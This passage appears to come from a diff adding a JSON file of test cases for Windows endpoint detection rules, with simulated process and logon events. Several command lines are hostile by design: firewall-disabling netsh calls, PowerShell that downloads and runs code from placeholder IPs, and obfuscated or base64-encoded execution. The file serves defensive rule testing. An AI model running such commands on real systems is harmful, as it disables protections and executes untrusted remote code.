+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Local\\Temp\\Temp1_invoice.zip\\invoice.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Local\\Temp\\Temp1_invoice.zip\\invoice.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_archive_temp_folder.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.exec_from_archive_temp_folder",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Local\\Temp\\7zO8A3B2C1D\\setup.exe",
+     "parent": "C:\\Program Files\\7-Zip\\7zFM.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Local\\Temp\\7zO8A3B2C1D\\setup.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_archive_temp_folder.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.exec_from_archive_temp_folder",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Local\\Temp\\Rar$EXa1234.5678\\document.exe",
+     "parent": "C:\\Program Files\\WinRAR\\WinRAR.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Local\\Temp\\Rar$EXa1234.5678\\document.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_archive_temp_folder.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.exec_from_startup_folder",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\helper.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\helper.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_startup_folder.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.exec_from_startup_folder",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\svc.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\ProgramData\\Microsoft\\Windows\\Start Menu\\Programs\\StartUp\\svc.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_startup_folder.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Public\\Libraries\\update.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\Public\\Libraries\\update.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_suspicious_folder.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\PerfLogs\\svc.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\PerfLogs\\svc.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_suspicious_folder.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.exec_from_suspicious_folder",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\$Recycle.Bin\\S-1-5-21-1004336348-1177238915-682003330-1001\\x.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\$Recycle.Bin\\S-1-5-21-1004336348-1177238915-682003330-1001\\x.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exec_from_suspicious_folder.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Local\\rclone\\rclone.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Local\\rclone\\rclone.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exfiltration_and_tunnel_tool_names.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\Downloads\\ngrok.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\alice\\Downloads\\ngrok.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exfiltration_and_tunnel_tool_names.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.exfiltration_and_tunnel_tool_names",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files (x86)\\cloudflared\\cloudflared.exe",
+     "parent": "C:\\Windows\\System32\\services.exe",
+     "line": "\"C:\\Program Files (x86)\\cloudflared\\cloudflared.exe\"",
+     "user": "system"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/exfiltration_and_tunnel_tool_names.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.firewall_turned_off",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\netsh.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "netsh advfirewall set allprofiles state off",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/firewall_turned_off.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.firewall_turned_off",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\netsh.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "netsh.exe advfirewall set publicprofile state off",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/firewall_turned_off.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.firewall_turned_off",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "cmd  /c  \"net^sh   advfirewall set  \"\"allprofiles\"\"  st^ate   off\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/firewall_turned_off.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/mmc_spawns_shell.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/mmc_spawns_shell.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.mmc_spawns_shell",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\mshta.exe",
+     "parent": "C:\\Windows\\System32\\mmc.exe",
+     "line": "\"C:\\Windows\\System32\\mshta.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/mmc_spawns_shell.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.new_credentials_logon",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "logon",
+     "type": 9,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "",
+     "workstation": "",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/new_credentials_logon.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.new_credentials_logon",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "logon",
+     "type": 9,
+     "outcome": "success",
+     "status": "",
+     "sub_status": "",
+     "auth": "Negotiate",
+     "src_ip": "::1",
+     "workstation": "WS-TEST-01",
+     "account": "jgarcia",
+     "domain": "OFICINA"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/new_credentials_logon.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.offensive_discovery_tool_names",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\Desktop\\SharpHound.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\alice\\Desktop\\SharpHound.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/offensive_discovery_tool_names.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.offensive_discovery_tool_names",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\Public\\AdFind.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Users\\Public\\AdFind.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/offensive_discovery_tool_names.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.offensive_discovery_tool_names",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files (x86)\\Advanced IP Scanner\\advanced_ip_scanner.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Program Files (x86)\\Advanced IP Scanner\\advanced_ip_scanner.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/offensive_discovery_tool_names.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_or_hta_spawns_discovery_command",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\whoami.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "line": "\"C:\\Windows\\System32\\whoami.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_hta_spawns_discovery_command.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_or_hta_spawns_discovery_command",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\nltest.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "\"C:\\Windows\\System32\\nltest.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_hta_spawns_discovery_command.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.office_or_hta_spawns_discovery_command",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\systeminfo.exe",
+     "parent": "C:\\Windows\\System32\\mshta.exe",
+     "line": "\"C:\\Windows\\System32\\systeminfo.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_hta_spawns_discovery_command.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_or_reader_spawns_from_user_writable_folder",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\ProgramData\\SyncHelper\\synchelper.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "\"C:\\ProgramData\\SyncHelper\\synchelper.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_reader_spawns_from_user_writable_folder.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_or_reader_spawns_from_user_writable_folder",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Roaming\\Updater\\upd.exe",
+     "parent": "C:\\Program Files (x86)\\Adobe\\Acrobat Reader DC\\Reader\\AcroRd32.exe",
+     "line": "\"C:\\Users\\alice\\AppData\\Roaming\\Updater\\upd.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_reader_spawns_from_user_writable_folder.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.office_or_reader_spawns_from_user_writable_folder",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\svcupd.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "line": "\"C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\svcupd.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_reader_spawns_from_user_writable_folder.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_or_script_host_spawns_compiler",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_script_host_spawns_compiler.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_or_script_host_spawns_compiler",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\vbc.exe",
+     "parent": "C:\\Windows\\System32\\wscript.exe",
+     "line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\vbc.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_script_host_spawns_compiler.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.office_or_script_host_spawns_compiler",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\jsc.exe",
+     "parent": "C:\\Windows\\System32\\mshta.exe",
+     "line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\jsc.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_or_script_host_spawns_compiler.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\rundll32.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+     "line": "\"C:\\Windows\\System32\\rundll32.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_spawns_lolbin.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\certutil.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "line": "\"C:\\Windows\\System32\\certutil.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_spawns_lolbin.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.office_spawns_lolbin",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\SysWOW64\\msiexec.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\ONENOTE.EXE",
+     "line": "\"C:\\Windows\\SysWOW64\\msiexec.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_spawns_lolbin.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.office_spawns_script_host",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\winword.exe",
+     "line": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_spawns_script_host.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.office_spawns_script_host",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\mshta.exe",
+     "parent": "C:\\Program Files\\Microsoft Office\\root\\Office16\\excel.exe",
+     "line": "\"C:\\Windows\\System32\\mshta.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/office_spawns_script_host.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.pasted_command_from_explorer",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "cmd /c curl https://203.0.113.10/step.txt -o %temp%\\step.txt & type %temp%\\step.txt",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/pasted_command_from_explorer.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.pasted_command_from_explorer",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "powershell   –W  1   \"-c\"  \"i`e`x  (g`cb)\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/pasted_command_from_explorer.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.pasted_command_from_explorer",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\explorer.exe",
+     "line": "\"C:\\Windows\\System32\\cmd.exe\" /c start /min powershell -e RwBlAHQALQBEAGEAdABlADsAIABHAGUAdAAtAEwAbwBjAGEAdABpAG8AbgA7ACAARwBlAHQALQBIAG8AcwB0AA==",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/pasted_command_from_explorer.test.json",
+    "place": 7
+   }
+  },
+  {
+   "rule": "rule.powershell_downloads_and_runs",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell -c \"Invoke-WebRequest https://203.0.113.20/tool.exe -OutFile $env:TEMP\\tool.exe; Start-Process $env:TEMP\\tool.exe\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_downloads_and_runs.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.powershell_downloads_and_runs",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell -c \"& ([scriptblock]::Create((irm 198.51.100.7/a)))\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_downloads_and_runs.test.json",
+    "place": 5
+   }
+  },
+  {
+   "rule": "rule.powershell_downloads_and_runs",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe -Command \"iwr https://files.example/setup.txt -UseBasicParsing | iex\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_downloads_and_runs.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.powershell_encoded_command",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe -enc RwBlAHQALQBEAGEAdABlAA==",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_encoded_command.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.powershell_encoded_command",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "pwsh --EncodedCommand RwBlAHQALQBEAGEAdABlAA==",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_encoded_command.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.powershell_encoded_command",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe   -NoProfile  /^e^n^C   \"RwBlAHQALQBEAGEAdABlAA==\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_encoded_command.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.powershell_hidden_window",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell -nop -w hid -c \"Get-Date\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_hidden_window.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.powershell_hidden_window",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe   /W   \"Hid`den\"   –NoP^rofile  -c  Get-Date",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_hidden_window.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.powershell_hidden_window",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\svchost.exe",
+     "line": "powershell.exe -win 1 -ep unrestricted -c \"Get-Date\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_hidden_window.test.json",
+    "place": 4
+   }
+  },
+  {
+   "rule": "rule.powershell_runs_decoded_text",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe -Command \"$t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('R2V0LURhdGU=')); iex $t\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_runs_decoded_text.test.json",
+    "place": 1
+   }
+  },
+  {
+   "rule": "rule.powershell_runs_decoded_text",
+   "form": 2,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "night",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell -c \"$s=New-Object IO.Compression.GzipStream([IO.MemoryStream][Convert]::FromBase64String('H4sIAAAAAAAA'),[IO.Compression.CompressionMode]::Decompress); Invoke-Expression (New-Object IO.StreamReader($s)).ReadToEnd()\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_runs_decoded_text.test.json",
+    "place": 2
+   }
+  },
+  {
+   "rule": "rule.powershell_runs_decoded_text",
+   "form": 3,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "weekend",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "parent": "C:\\Windows\\System32\\cmd.exe",
+     "line": "powershell.exe   –c   \"i`e`x  ([Text.Encoding]::'UTF8'.GetString([Convert]::('From'+'x');[Convert]::Fro`mBase`64String('R2V0LURhdGU=')))\"",
+     "user": "person"
+    }
+   ],
+   "main": 0,
+   "from": {
+    "file": "rules/tests/powershell_runs_decoded_text.test.json",
+    "place": 3
+   }
+  },
+  {
+   "rule": "rule.proxy_binary_spawns_shell",
+   "form": 1,
+   "what": "a case of the rule's own tests, with what the agent would also send",
+   "when": "working-hours",
+   "events": [
+    {
+     "class": "process",
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "parent": "C:\\Windows\\System32\\rundll32.exe",
